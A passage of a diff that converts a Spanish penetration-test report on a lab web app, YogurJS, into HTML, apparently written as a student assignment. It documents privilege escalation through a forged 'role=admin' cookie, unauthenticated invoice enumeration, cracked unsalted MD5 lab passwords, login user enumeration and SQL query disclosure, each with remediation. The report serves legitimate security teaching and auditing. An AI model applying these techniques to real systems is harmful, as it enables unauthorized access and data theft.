+<ul><li><strong>Acceso alcanzado:</strong> credenciales en texto claro de las 3 cuentas, incluida la de administrador.</li><li><strong>Condiciones:</strong> requiere haber obtenido primero los hash (encadena con VULN-01). <code>AC:H</code> refleja el paso de crackeo.</li></ul>
+<h3>f. Remediación</h3>
+<ul><li><strong>Solución Inmediata (<em>Workaround</em>):</strong> forzar restablecimiento de todas las contraseñas y rehash con un algoritmo moderno.</li><li><strong>Solución Permanente:</strong> usar una función de derivación de contraseñas lenta y con sal (<strong>bcrypt, scrypt o Argon2</strong>) con factor de trabajo adecuado; nunca MD5/SHA simples.</li></ul>
+<hr/>
+<h2>7.5 Hallazgo VULN-05: Fuga de <code>password_hash</code> y enumeración de usuarios en <code>/api/login</code></h2>
+<h3>a. Clasificación</h3>
+<ul><li><strong>Categoría OWASP Top 10:2025:</strong> <code>A07:2025 — Authentication Failures</code></li><li><strong>Prueba OWASP WSTG v4.2:</strong> <code>WSTG-ATHN-03 (Testing for Account Enumeration) / WSTG-IDNT-04</code></li><li><strong>Identificador CWE:</strong> <code>CWE-204: Observable Response Discrepancy</code> (relacionado: <code>CWE-200: Exposure of Sensitive Information</code>)</li><li><strong>Puntaje y Vector CVSS v3.1:</strong> <code>5.3 (Medio) — CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N</code></li></ul>
+<h3>b. Ubicación</h3>
+<ul><li><strong>Funcionalidad:</strong> autenticación por API.</li><li><strong>URL / Endpoint:</strong> <code>https://yogurjs.iti922.tusandbox.com/api/login</code></li><li><strong>Método HTTP:</strong> <code>POST</code></li></ul>
+<h3>c. Descripción Técnica e Impacto Técnico</h3>
+<p>Dos problemas en el mismo endpoint:</p>
+<ol><li><strong>Enumeración de usuarios:</strong> la API responde con mensajes distintos para un usuario inexistente (<code>{&quot;error&quot;:&quot;No such user&quot;}</code>) frente a una contraseña incorrecta (<code>{&quot;error&quot;:&quot;Wrong password&quot;}</code>), permitiendo descubrir qué correos son cuentas válidas.</li><li><strong>Fuga de credencial:</strong> en un login exitoso, la respuesta JSON incluye el campo <code>password_hash</code>, exponiendo material sensible innecesariamente al cliente.</li></ol>
+<h3>d. Prueba de Concepto (PoC) Paso a Paso</h3>
+<p><strong>Petición HTTP (enumeración y autenticación en <code>/api/login</code>):</strong></p>
+<pre><code>POST /api/login HTTP/1.1
 Host: yogurjs.iti922.tusandbox.com
-Cookie: session=1.1796202757.197f0cbc...; role=admin
-```
-
-**Resultado observado (`poc_all_output.txt`):**
-```text
-viewer + role=viewer -> /users : 307
-viewer + role=admin  -> /users : 200 (200 = ADMIN)
-```
-
-**Captura de Evidencia:** `../evidencias/screenshots/authz_privesc_viewer_as_admin_01.png`, `../evidencias/screenshots/authz_admin_users_01.png`, `../evidencias/screenshots/authz_admin_dashboard_01.png`
-
-### e. Datos o Acceso Obtenido y Condiciones de Reproducibilidad
-- **Acceso alcanzado:** panel de administración `/users` y funciones de gestión con rol `admin`, partiendo de una cuenta `viewer`.
-- **Condiciones:** requiere una sesión válida de cualquier nivel (incluida la de menor privilegio).
-
-### f. Remediación
-- **Solución Inmediata (*Workaround*):** ignorar en el servidor cualquier cookie `role` entrante y recalcular el rol en cada petición a partir del identificador de sesión.
-- **Solución Permanente:** almacenar el rol **solo del lado del servidor** (en el almacén de sesión), eliminar la cookie `role`, y aplicar verificación de autorización centralizada (middleware) en todas las rutas y Server Actions administrativas.
-
----
-
-## 7.3 Hallazgo VULN-03: IDOR / Falta de autenticación en la consulta de facturas
-
-### a. Clasificación
-- **Categoría OWASP Top 10:2025:** `A01:2025 — Broken Access Control`
-- **Prueba OWASP WSTG v4.2:** `WSTG-ATHZ-04 (Insecure Direct Object References)`
-- **Identificador CWE:** `CWE-639: Authorization Bypass Through User-Controlled Key` (relacionado: `CWE-306: Missing Authentication for Critical Function`)
-- **Puntaje y Vector CVSS v3.1:** `7.5 (Alto) — CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N`
-
-### b. Ubicación
-- **Funcionalidad:** consulta de facturas.
-- **URL / Endpoint:** `https://yogurjs.iti922.tusandbox.com/api/invoices/{id}`
-- **Método HTTP:** `GET`
-- **Parámetro:** `id` (entero secuencial en la ruta)
-
-### c. Descripción Técnica e Impacto Técnico
-El endpoint devuelve la factura indicada por `id` **sin exigir autenticación ni verificar la propiedad** del recurso. Al ser los identificadores enteros secuenciales, un atacante puede enumerar (`1, 2, 3, …`) y extraer todas las facturas del sistema, incluyendo el nombre del cliente y el monto total, exponiendo información financiera y comercial de todas las empresas clientes.
-
-### d. Prueba de Concepto (PoC) Paso a Paso
-1. Solicitar facturas por ID sin enviar cookies de sesión:
-
-**Petición HTTP:**
-```http
-GET /api/invoices/1 HTTP/2
-Host: yogurjs.iti922.tusandbox.com
-```
-
-**Resultado observado (enumeración 1–5, sin autenticación):**
-```text
-factura 1: "client_name":"Soda La Esquina"    "total":237.3
-factura 2: "client_name":"Ferreteria El Clavo" "total":203.4
-factura 3: "client_name":"Cafe Volcan"         "total":135.37
-factura 4: "client_name":"Tico Tours"          "total":40.12
-factura 5: "client_name":"Libreria Central"    "total":41.95
-```
-
-**Captura de Evidencia:** `../evidencias/screenshots/authz_idor_invoice_01.png`
-
-### e. Datos o Acceso Obtenido y Condiciones de Reproducibilidad
-- **Datos alcanzados:** todas las facturas enumerables (cliente y monto), sin credenciales.
-- **Condiciones:** **no requiere autenticación**; IDs secuenciales predecibles.
-
-### f. Remediación
-- **Solución Inmediata (*Workaround*):** exigir sesión válida en `/api/invoices/*` y denegar peticiones anónimas.
-- **Solución Permanente:** aplicar verificación de autorización por propiedad (el usuario solo ve sus facturas / las de su tenant) y sustituir los IDs secuenciales por identificadores no predecibles (UUID).
-
----
-
-## 7.4 Hallazgo VULN-04: Almacenamiento de contraseñas con MD5 sin sal
-
-### a. Clasificación
-- **Categoría OWASP Top 10:2025:** `A04:2025 — Cryptographic Failures`
-- **Prueba OWASP WSTG v4.2:** `WSTG-ATHN-07 (Testing for Weak Password Policy) / WSTG-CRYP`
-- **Identificador CWE:** `CWE-916: Use of Password Hash With Insufficient Computational Effort` (relacionado: `CWE-759: Use of a One-Way Hash without a Salt`)
-- **Puntaje y Vector CVSS v3.1:** `5.9 (Medio) — CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:N/A:N`
-
-### b. Ubicación
-- **Funcionalidad:** almacenamiento de credenciales en la tabla `users` (campo `password_hash`).
-
-### c. Descripción Técnica e Impacto Técnico
-Las contraseñas se almacenan como **MD5 sin sal**, un algoritmo rápido y criptográficamente roto. Una vez obtenidos los hash (vía VULN-01), su reversión es trivial mediante tablas *rainbow* o diccionarios. Esto convierte cualquier fuga de la base de datos en un compromiso inmediato de todas las credenciales, y facilita el reúso de contraseñas en otros servicios.
-
-### d. Prueba de Concepto (PoC) Paso a Paso
-1. Tomar los hash extraídos en VULN-01 y verificarlos contra el diccionario:
-
-```text
-21232f297a57a5a743894a0e4a801fc3  == md5("admin")
-5f4dcc3b5aa765d61d8327deb882cf99  == md5("password")
-4b2a1529867b8d697685b1722ccd0149  == md5("viewer")
-```
-
-Los tres hash se revierten de inmediato (`evidencias/tool_outputs/poc_all_output.txt`). Resultado: `admin@yogur.test:admin`, `accountant@yogur.test:password`, `viewer@yogur.test:viewer`.
-
-### e. Datos o Acceso Obtenido y Condiciones de Reproducibilidad
-- **Acceso alcanzado:** credenciales en texto claro de las 3 cuentas, incluida la de administrador.
-- **Condiciones:** requiere haber obtenido primero los hash (encadena con VULN-01). `AC:H` refleja el paso de crackeo.
-
-### f. Remediación
-- **Solución Inmediata (*Workaround*):** forzar restablecimiento de todas las contraseñas y rehash con un algoritmo moderno.
-- **Solución Permanente:** usar una función de derivación de contraseñas lenta y con sal (**bcrypt, scrypt o Argon2**) con factor de trabajo adecuado; nunca MD5/SHA simples.
-
----
-
-## 7.5 Hallazgo VULN-05: Fuga de `password_hash` y enumeración de usuarios en `/api/login`
-
-### a. Clasificación
-- **Categoría OWASP Top 10:2025:** `A07:2025 — Authentication Failures`
-- **Prueba OWASP WSTG v4.2:** `WSTG-ATHN-03 (Testing for Account Enumeration) / WSTG-IDNT-04`
-- **Identificador CWE:** `CWE-204: Observable Response Discrepancy` (relacionado: `CWE-200: Exposure of Sensitive Information`)
-- **Puntaje y Vector CVSS v3.1:** `5.3 (Medio) — CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N`
-
-### b. Ubicación
-- **Funcionalidad:** autenticación por API.
-- **URL / Endpoint:** `https://yogurjs.iti922.tusandbox.com/api/login`
-- **Método HTTP:** `POST`
-
-### c. Descripción Técnica e Impacto Técnico
-Dos problemas en el mismo endpoint:
-1. **Enumeración de usuarios:** la API responde con mensajes distintos para un usuario inexistente (`{"error":"No such user"}`) frente a una contraseña incorrecta (`{"error":"Wrong password"}`), permitiendo descubrir qué correos son cuentas válidas.
-2. **Fuga de credencial:** en un login exitoso, la respuesta JSON incluye el campo `password_hash`, exponiendo material sensible innecesariamente al cliente.
-
-### d. Prueba de Concepto (PoC) Paso a Paso
-```text
-usuario inexistente: {"error":"No such user"}
-usuario válido (clave mala): {"error":"Wrong password"}
-
-login correcto (admin): "role":"admin"  "password_hash":"21232f297a57a5a743894a0e4a801fc3"
-```
-
-**Captura de Evidencia:** `../evidencias/screenshots/login_athn_01.png`
-
-### e. Datos o Acceso Obtenido y Condiciones de Reproducibilidad
-- **Datos alcanzados:** confirmación de cuentas válidas por enumeración (sin autenticación) y exposición del `password_hash` tras un login exitoso.
-- **Condiciones:** la enumeración no requiere credenciales; la fuga de hash requiere un login válido.
-
-### f. Remediación
-- **Solución Inmediata (*Workaround*):** unificar el mensaje de error a uno genérico (`"Credenciales inválidas"`) y eliminar `password_hash` del cuerpo de respuesta.
-- **Solución Permanente:** nunca devolver material de credenciales al cliente; aplicar limitación de intentos (*rate limiting*) y tiempos de respuesta constantes para mitigar enumeración por temporización.
-
----
-
-## 7.6 Hallazgo VULN-06: Divulgación de la consulta SQL cruda en la respuesta de la API
-
-### a. Clasificación
-- **Categoría OWASP Top 10:2025:** `A02:2025 — Security Misconfiguration`
-- **Prueba OWASP WSTG v4.2:** `WSTG-ERRH-01 (Testing for Improper Error Handling) / WSTG-INFO-05`
-- **Identificador CWE:** `CWE-209: Generation of Error Message Containing Sensitive Information` (relacionado: `CWE-200`)
-- **Puntaje y Vector CVSS v3.1:** `5.3 (Medio) — CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N`
-
-### b. Ubicación
-- **URL / Endpoint:** `https://yogurjs.iti922.tusandbox.com/api/products`
-- **Método HTTP:** `GET` — campo `query` del JSON de respuesta.
-
-### c. Descripción Técnica e Impacto Técnico
-La respuesta de `/api/products` incluye un campo `query` con la **sentencia SQL completa ejecutada en el servidor**. Esto expone la estructura interna de la base de datos (tablas, columnas, cláusula `ILIKE`) y confirma directamente el punto de inyección, reduciendo drásticamente el esfuerzo necesario para explotar VULN-01.
-
-### d. Prueba de Concepto (PoC) Paso a Paso
-**Petición:** `GET /api/products?q=Web`
-
-**Respuesta (fragmento):**
-```json
-{"query":"SELECT id, name, kind, price, tax_rate FROM products WHERE name ILIKE '%Web%' ORDER BY name","rows":[{"id":1,"name":"Web hosting","kind":"service","price":120,"tax_rate":13}]}
-```
-
-**Captura de Evidencia:** `../evidencias/screenshots/conf_products_queryecho_01.png`
-
-### e. Datos o Acceso Obtenido y Condiciones de Reproducibilidad
-- **Datos alcanzados:** esquema parcial de la base de datos y confirmación del vector de inyección.
-- **Condiciones:** no requiere autenticación.
-
-### f. Remediación
-- **Solución Inmediata (*Workaround*):** eliminar el campo `query` de la respuesta en producción.
-- **Solución Permanente:** separar entornos; nunca devolver detalles de depuración, consultas ni *stack traces* al cliente; registrar esa información solo en logs internos.
-
----
-
-# 8. Post-Explotación y Cadenas de Ataque
-
-*(Extensión objetivo: 3–5 páginas)*
-
-## 8.1 Análisis de Impacto por Hallazgo Crítico
-
-| Hallazgo | Acceso Inicial | Escalamiento Alcanzado | Persistencia Posible | Datos Accesibles | Impacto CIA (C / I / D) |
-| :--- | :--- | :--- | :--- | :--- | :--- |
-| **VULN-01** | Ninguno (anónimo) | Lectura total de la BD `yogur` | Reutilización de credenciales extraídas | `users`, `clients`, `invoices` completas | **C:** Alto / **I:** Alto / **D:** Bajo |
-| **VULN-02** | Cuenta `viewer` | Rol `admin` en `/users` | Cookie `role=admin` persistente | Panel de administración y gestión de usuarios | **C:** Alto / **I:** Alto / **D:** Bajo |
-| **VULN-03** | Ninguno (anónimo) | — (acceso horizontal) | — | Todas las facturas (cliente, monto) | **C:** Alto / **I:** Ninguno / **D:** Ninguno |
-
-## 8.2 Diagrama de Cadena de Ataque
-
-La auditoría demostró una cadena completa de compromiso que parte de un atacante **sin credenciales** y culmina en control administrativo:
-
-```mermaid
-flowchart LR
-    P1["1. Recon: /api/products refleja la consulta SQL (VULN-06)"] --> P2["2. SQLi UNION en q= → volcado de users con hash y roles (VULN-01)"]
-    P2 --> P3["3. Hash MD5 sin sal → crackeo trivial: admin:admin (VULN-04)"]
-    P3 --> P4["4. Login como admin / o viewer + cookie role=admin (VULN-02)"]
-    P4 --> P5["5. Control total: panel /users, facturas y datos fiscales de clientes (VULN-03)"]
-```
-
-**Narrativa:** la divulgación de la consulta (VULN-06) confirma el punto de inyección; la SQLi (VULN-01) extrae la tabla `users`; el hashing débil (VULN-04) revierte las contraseñas al instante; con ellas —o directamente manipulando la cookie `role` (VULN-02)— se obtiene acceso administrativo; y de forma paralela (VULN-03) ya se exponía toda la facturación sin autenticación alguna. El tiempo estimado de ejecución de la cadena completa es inferior a 10 minutos.
-
----
-
-# 9. Matriz de Vulnerabilidades
-
-*(Extensión objetivo: 1–2 páginas)*
-
-## 9.1 Tabla Consolidada de Hallazgos
-
-| ID | Nombre del Hallazgo | Categoría OWASP Top 10:2025 | CWE | CVSS v3.1 | Severidad | Estado |
-| :---: | :--- | :--- | :---: | :---: | :---: | :---: |
-| **VULN-01** | Inyección SQL no autenticada en `/api/products` | A05:2025 — Injection | CWE-89 | 9.1 | 🔴 Crítica | Confirmado |
-| **VULN-02** | Escalada de privilegios por cookie `role` | A01:2025 — Broken Access Control | CWE-602 | 8.1 | 🟠 Alta | Confirmado |
-| **VULN-03** | IDOR / falta de auth en `/api/invoices/{id}` | A01:2025 — Broken Access Control | CWE-639 | 7.5 | 🟠 Alta | Confirmado |
-| **VULN-04** | Contraseñas en MD5 sin sal | A04:2025 — Cryptographic Failures | CWE-916 | 5.9 | 🟡 Media | Confirmado |
-| **VULN-05** | Fuga de `password_hash` y enumeración en `/api/login` | A07:2025 — Authentication Failures | CWE-204 | 5.3 | 🟡 Media | Confirmado |
-| **VULN-06** | Divulgación de la consulta SQL cruda | A02:2025 — Security Misconfiguration | CWE-209 | 5.3 | 🟡 Media | Confirmado |
-
-## 9.2 Distribución por Severidad y Categoría
-
-```mermaid
-pie showData
-    title Hallazgos por Severidad
-    "Crítica" : 1
-    "Alta" : 2
-    "Media" : 3
-```
-
-- **Por categoría OWASP:** A01 (2), A05 (1), A04 (1), A07 (1), A02 (1) → **5 categorías distintas**, cumpliendo el requisito mínimo.
-
----
-
-# 10. Conclusiones y Recomendaciones
-
-*(Extensión objetivo: 3–4 páginas)*
-
-## 10.1 Patrones de Debilidad Observados
-1. **Confianza en el cliente en arquitecturas Next.js:** el rol se transporta en una cookie manipulable (VULN-02) y la interfaz asume controles que el servidor no aplica. Las rutas de API y Server Actions son endpoints HTTP públicos y deben validar sesión y autorización en cada invocación.
-2. **Ausencia de validación y parametrización de entradas:** la concatenación directa en SQL (VULN-01) y el eco de la consulta (VULN-06) revelan que la entrada del usuario llega sin saneamiento al motor de base de datos.
-3. **Gestión criptográfica y de credenciales deficiente:** MD5 sin sal (VULN-04) y la exposición de `password_hash` (VULN-05) convierten cualquier fuga en un compromiso total e inmediato.
-4. **Falta de defensa en profundidad:** no hay verificación de autenticación en endpoints sensibles (VULN-03) ni mensajes de error genéricos (VULN-05).
-
-## 10.2 Plan de Remediación Priorizado
-
-| Prioridad | Hallazgo(s) a Mitigar | Acción Recomendada | Esfuerzo | Impacto de Mitigación | Plazo Sugerido |
-| :---: | :--- | :--- | :---: | :---: | :---: |
-| **P1 (Inmediata)** | VULN-01, VULN-03 | Consultas parametrizadas y verificación obligatoria de autenticación/propiedad en todos los endpoints de API | Medio | Crítico | 24 – 72 horas |
-| **P1 (Inmediata)** | VULN-02 | Derivar el rol desde la sesión del servidor; eliminar la cookie `role` | Bajo | Crítico | 24 – 72 horas |
-| **P2 (Corto Plazo)** | VULN-04, VULN-05 | Migrar a bcrypt/Argon2 + reset de contraseñas; quitar `password_hash` de respuestas y unificar errores de login | Medio | Alto | 1 – 2 semanas |
-| **P3 (Mediano Plazo)** | VULN-06 | Eliminar salida de depuración; endurecer cabeceras de seguridad (CSP, HSTS, ocultar `X-Powered-By`) | Bajo | Medio | 2 – 4 semanas |
-
-## 10.3 Mejoras de Arquitectura
-- Implementar un **middleware de autorización centralizado** en Next.js que valide sesión y rol antes de ejecutar cualquier Server Action o ruta de API.
-- Aplicar **mínimo privilegio** al usuario de base de datos del servicio de catálogo (sin acceso a `users`).
-- Incorporar **análisis estático (SAST) y revisión de seguridad** en el pipeline antes de cada despliegue.
-
----
-
-# 11. Anexos
-
-- **Anexo A — Glosario de Términos:** PTES, OWASP WSTG, CVSS, CWE, RSC (React Server Components), SQLi, IDOR, RBAC, MD5.
-- **Anexo B — Salidas de Herramientas:** `evidencias/tool_outputs/nmap_scan.txt`, `poc_all_output.txt`, `sqli_users_dump.json`, `sqli_clients_dump.json`, `admin_cookies.txt`.
-- **Anexo C — Desglose de Cálculos CVSS:** vectores completos documentados en cada hallazgo (§7) y consolidados en la matriz (§9.1).
-- **Anexo D — Scripts de PoC:** `evidencias/poc_scripts/poc_all.sh` (reproduce los 6 hallazgos), `login_try.sh`.
-- **Anexo E — Bitácora Completa:** `bitacora/lab_notebook.md`.
-- **Anexo F — Contribuciones por Integrante:**
-  - **Daniel Saborio:** reconocimiento, explotación de VULN-01 a VULN-06, scripts de PoC y redacción del informe técnico.
-  - **Alejandro Cordero:** modelado de amenazas, análisis de impacto y cadenas de ataque, cálculo CVSS y redacción del informe ejecutivo.
-</script>
-<div id="content">Renderizando…</div>
-<script src="https://cdn.jsdelivr.net/npm/marked/marked.min.js"></script>
-<script src="https://cdn.jsdelivr.net/npm/mermaid@11/dist/mermaid.min.js"></script>
-<script>
-  const raw = document.getElementById('md').textContent;
-  marked.setOptions({ gfm: true, breaks: false });
-  const el = document.getElementById('content');
-  el.innerHTML = marked.parse(raw);
-  // Convertir bloques ```mermaid (marked -> <pre><code class="language-mermaid">) en <div class="mermaid">
-  el.querySelectorAll('code.language-mermaid').forEach(c => {
-    const d = document.createElement('div');
-    d.className = 'mermaid';
-    d.textContent = c.textContent;
-    c.closest('pre').replaceWith(d);
-  });
-  mermaid.initialize({ startOnLoad: false, theme: 'neutral', securityLevel: 'loose' });
-  mermaid.run({ querySelector: '.mermaid' }).finally(() => el.classList.add('ready'));
-  setTimeout(() => el.classList.add('ready'), 1500);
-</script>
+Content-Type: application/json
+
+{&quot;email&quot;:&quot;admin@yogur.test&quot;,&quot;password&quot;:&quot;&lt;verificado_en_laboratorio&gt;&quot;}</code></pre>
+<p><strong>Respuestas observadas:</strong></p>
+<pre><code>1) Usuario inexistente → HTTP 401: {&quot;error&quot;:&quot;No such user&quot;}
+2) Usuario válido (clave incorrecta) → HTTP 401: {&quot;error&quot;:&quot;Wrong password&quot;}
+3) Login exitoso → HTTP 200 (Set-Cookie: session=... HttpOnly; role=admin):
+   {&quot;token&quot;:&quot;1.1796466819...&quot;,&quot;user&quot;:{&quot;id&quot;:1,&quot;name&quot;:&quot;Ana Admin&quot;,&quot;email&quot;:&quot;admin@yogur.test&quot;,&quot;role&quot;:&quot;admin&quot;,&quot;active&quot;:true,&quot;password_hash&quot;:&quot;21232f297a57a5a743894a0e4a801fc3&quot;}}</code></pre>
+<figure><img src="../evidencias/screenshots/login_athn_01.png" alt="Evidencia VULN-05: Pantalla de autenticación en https://yogurjs.iti922.tusandbox.com/login (petición completa capturada en evidencias/burp_zap/history_zap.har)"/><figcaption>Evidencia VULN-05: Pantalla de autenticación en https://yogurjs.iti922.tusandbox.com/login (petición completa capturada en evidencias/burp_zap/history_zap.har)</figcaption></figure>
+<p><strong>Archivos de evidencia:</strong> <code>../evidencias/screenshots/login_athn_01.png</code>, <code>../evidencias/burp_zap/history_zap.har</code> (mensajes ZAP #9–#11)</p>
+<h3>e. Datos o Acceso Obtenido y Condiciones de Reproducibilidad</h3>
+<ul><li><strong>Datos alcanzados:</strong> confirmación de cuentas válidas por enumeración (sin autenticación) y exposición del <code>password_hash</code> tras un login exitoso.</li><li><strong>Condiciones:</strong> la enumeración no requiere credenciales; la fuga de hash requiere un login válido.</li></ul>
+<h3>f. Remediación</h3>
+<ul><li><strong>Solución Inmediata (<em>Workaround</em>):</strong> unificar el mensaje de error a uno genérico (<code>&quot;Credenciales inválidas&quot;</code>) y eliminar <code>password_hash</code> del cuerpo de respuesta.</li><li><strong>Solución Permanente:</strong> nunca devolver material de credenciales al cliente; aplicar limitación de intentos (<em>rate limiting</em>) y tiempos de respuesta constantes para mitigar enumeración por temporización.</li></ul>
+<hr/>
+<h2>7.6 Hallazgo VULN-06: Divulgación de la consulta SQL cruda en la respuesta de la API</h2>
+<h3>a. Clasificación</h3>
+<ul><li><strong>Categoría OWASP Top 10:2025:</strong> <code>A02:2025 — Security Misconfiguration</code></li><li><strong>Prueba OWASP WSTG v4.2:</strong> <code>WSTG-ERRH-01 (Testing for Improper Error Handling) / WSTG-INFO-05</code></li><li><strong>Identificador CWE:</strong> <code>CWE-209: Generation of Error Message Containing Sensitive Information</code> (relacionado: <code>CWE-200</code>)</li><li><strong>Puntaje y Vector CVSS v3.1:</strong> <code>5.3 (Medio) — CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N</code></li></ul>
+<h3>b. Ubicación</h3>
+<ul><li><strong>URL / Endpoint:</strong> <code>https://yogurjs.iti922.tusandbox.com/api/products</code></li><li><strong>Método HTTP:</strong> <code>GET</code> — campo <code>query</code> del JSON de respuesta.</li></ul>
+<h3>c. Descripción Técnica e Impacto Técnico</h3>
+<p>La respuesta de <code>/api/products</code> incluye un campo <code>query</code> con la <strong>sentencia SQL completa ejecutada en el servidor</strong>. Esto expone la estructura interna de la base de datos (tablas, columnas, cláusula <code>ILIKE</code>) y confirma directamente el punto de inyección, reduciendo drásticamente el esfuerzo necesario para explotar VULN-01.</p>
+<h3>d. Prueba de Concepto (PoC) Paso a Paso</h3>
+<p><strong>Petición:</strong> <code>GET /api/products?q=Web</code></p>
+<p><strong>Respuesta (fragmento):</strong></p>
+<pre><code>{&quot;query&quot;:&quot;SELECT id, name, kind, price, tax_rate FROM products WHERE name ILIKE &#x27;%Web%&#x27; ORDER BY name&quot;,&quot;rows&quot;:[{&quot;id&quot;:1,&quot;name&quot;:&quot;Web hosting&quot;,&quot;kind&quot;:&quot;service&quot;,&quot;price&quot;:120,&quot;tax_rate&quot;:13}]}</code></pre>
+<figure><img src="../evidencias/screenshots/conf_products_queryecho_01.png" alt="Evidencia VULN-06: Campo query con sentencia SQL cruda en GET https://yogurjs.iti922.tusandbox.com/api/products?q=zzz"/><figcaption>Evidencia VULN-06: Campo query con sentencia SQL cruda en GET https://yogurjs.iti922.tusandbox.com/api/products?q=zzz</figcaption></figure>
+<p><strong>Archivo de evidencia:</strong> <code>../evidencias/screenshots/conf_products_queryecho_01.png</code></p>
+<h3>e. Datos o Acceso Obtenido y Condiciones de Reproducibilidad</h3>
+<ul><li><strong>Datos alcanzados:</strong> esquema parcial de la base de datos y confirmación del vector de inyección.</li><li><strong>Condiciones:</strong> no requiere autenticación.</li></ul>
+<h3>f. Remediación</h3>
+<ul><li><strong>Solución Inmediata (<em>Workaround</em>):</strong> eliminar el campo <code>query</code> de la respuesta en producción.</li><li><strong>Solución Permanente:</strong> separar entornos; nunca devolver detalles de depuración, consultas ni <em>stack traces</em> al cliente; registrar esa información solo en logs internos.</li></ul>
+<hr/>
+<h1>8. Post-Explotación y Cadenas de Ataque</h1>
+<h2>8.1 Análisis de Impacto por Hallazgo Crítico</h2>
+<table><thead><tr><th style="text-align:left">Hallazgo</th><th style="text-align:left">Acceso Inicial</th><th style="text-align:left">Escalamiento Alcanzado</th><th style="text-align:left">Persistencia Posible</th><th style="text-align:left">Datos Accesibles</th><th style="text-align:left">Impacto CIA (C / I / D)</th></tr></thead><tbody><tr><td style="text-align:left"><strong>VULN-01</strong></td><td style="text-align:left">Ninguno (anónimo)</td><td style="text-align:left">Lectura total de la BD <code>yogur</code></td><td style="text-align:left">Reutilización de credenciales extraídas</td><td style="text-align:left"><code>users</code>, <code>clients</code>, <code>invoices</code> completas</td><td style="text-align:left"><strong>C:</strong> Alto / <strong>I:</strong> Alto / <strong>D:</strong> Bajo</td></tr><tr><td style="text-align:left"><strong>VULN-02</strong></td><td style="text-align:left">Cuenta <code>viewer</code></td><td style="text-align:left">Rol <code>admin</code> en <code>/users</code></td><td style="text-align:left">Cookie <code>role=admin</code> persistente</td><td style="text-align:left">Panel de administración y gestión de usuarios</td><td style="text-align:left"><strong>C:</strong> Alto / <strong>I:</strong> Alto / <strong>D:</strong> Bajo</td></tr><tr><td style="text-align:left"><strong>VULN-03</strong></td><td style="text-align:left">Ninguno (anónimo)</td><td style="text-align:left">— (acceso horizontal)</td><td style="text-align:left">—</td><td style="text-align:left">Todas las facturas (cliente, monto)</td><td style="text-align:left"><strong>C:</strong> Alto / <strong>I:</strong> Ninguno / <strong>D:</strong> Ninguno</td></tr></tbody></table>
+<h2>8.2 Diagrama de Cadena de Ataque</h2>
+<p>La auditoría demostró una cadena completa de compromiso que parte de un atacante <strong>sin credenciales</strong> y culmina en control administrativo:</p>
+<figure><img src="diagramas/cadena_ataque.png" alt="Diagrama de la Cadena de Ataque de anónimo a administrador en YogurJS"/><figcaption>Diagrama de la Cadena de Ataque de anónimo a administrador en YogurJS</figcaption></figure>
+<p><strong>Narrativa:</strong> la divulgación de la consulta (VULN-06) confirma el punto de inyección; la SQLi (VULN-01) extrae la tabla <code>users</code>; el hashing débil (VULN-04) revierte las contraseñas al instante; con ellas —o directamente manipulando la cookie <code>role</code> (VULN-02)— se obtiene acceso administrativo; y de forma paralela (VULN-03) ya se exponía toda la facturación sin autenticación alguna. El tiempo estimado de ejecución de la cadena completa es inferior a 10 minutos.</p>
+<hr/>
+<h1>9. Matriz de Vulnerabilidades</h1>
+<h2>9.1 Tabla Consolidada de Hallazgos</h2>
+<table><thead><tr><th style="text-align:center">ID</th><th style="text-align:left">Nombre del Hallazgo</th><th style="text-align:left">Categoría OWASP Top 10:2025</th><th style="text-align:center">CWE</th><th style="text-align:center">CVSS v3.1</th><th style="text-align:center">Severidad</th><th style="text-align:center">Estado</th></tr></thead><tbody><tr><td style="text-align:center"><strong>VULN-01</strong></td><td style="text-align:left">Inyección SQL no autenticada en <code>/api/products</code></td><td style="text-align:left">A05:2025 — Injection</td><td style="text-align:center">CWE-89</td><td style="text-align:center">9.1</td><td style="text-align:center">Crítica</td><td style="text-align:center">Confirmado</td></tr><tr><td style="text-align:center"><strong>VULN-02</strong></td><td style="text-align:left">Escalada de privilegios por cookie <code>role</code></td><td style="text-align:left">A01:2025 — Broken Access Control</td><td style="text-align:center">CWE-602</td><td style="text-align:center">8.1</td><td style="text-align:center">Alta</td><td style="text-align:center">Confirmado</td></tr><tr><td style="text-align:center"><strong>VULN-03</strong></td><td style="text-align:left">IDOR / falta de auth en <code>/api/invoices/{id}</code></td><td style="text-align:left">A01:2025 — Broken Access Control</td><td style="text-align:center">CWE-639</td><td style="text-align:center">7.5</td><td style="text-align:center">Alta</td><td style="text-align:center">Confirmado</td></tr><tr><td style="text-align:center"><strong>VULN-04</strong></td><td style="text-align:left">Contraseñas en MD5 sin sal</td><td style="text-align:left">A04:2025 — Cryptographic Failures</td><td style="text-align:center">CWE-916</td><td style="text-align:center">5.9</td><td style="text-align:center">Media</td><td style="text-align:center">Confirmado</td></tr><tr><td style="text-align:center"><strong>VULN-05</strong></td><td style="text-align:left">Fuga de <code>password_hash</code> y enumeración en <code>/api/login</code></td><td style="text-align:left">A07:2025 — Authentication Failures</td><td style="text-align:center">CWE-204</td><td style="text-align:center">5.3</td><td style="text-align:center">Media</td><td style="text-align:center">Confirmado</td></tr><tr><td style="text-align:center"><strong>VULN-06</strong></td><td style="text-align:left">Divulgación de la consulta SQL cruda</td><td style="text-align:left">A02:2025 — Security Misconfiguration</td><td style="text-align:center">CWE-209</td><td style="text-align:center">5.3</td><td style="text-align:center">Media</td><td style="text-align:center">Confirmado</td></tr></tbody></table>
+<h2>9.2 Distribución por Severidad y Categoría</h2>
+<figure><img src="diagramas/hallazgos_severidad_categoria.png" alt="Gráficos de Distribución de Hallazgos por Severidad y Categoría OWASP Top 10:2025"/><figcaption>Gráficos de Distribución de Hallazgos por Severidad y Categoría OWASP Top 10:2025</figcaption></figure>
+<ul><li><strong>Por severidad:</strong> 1 Crítica (16.7 %), 2 Altas (33.3 %), 3 Medias (50.0 %), 0 Bajas.</li><li><strong>Por categoría OWASP Top 10:2025:</strong> A01 (2), A05 (1), A04 (1), A07 (1), A02 (1) → <strong>5 categorías distintas</strong>, cumpliendo el requisito mínimo del enunciado.</li></ul>
+<hr/>
+<h1>10. Conclusiones y Recomendaciones</h1>
+<h2>10.1 Patrones de Debilidad Observados</h2>
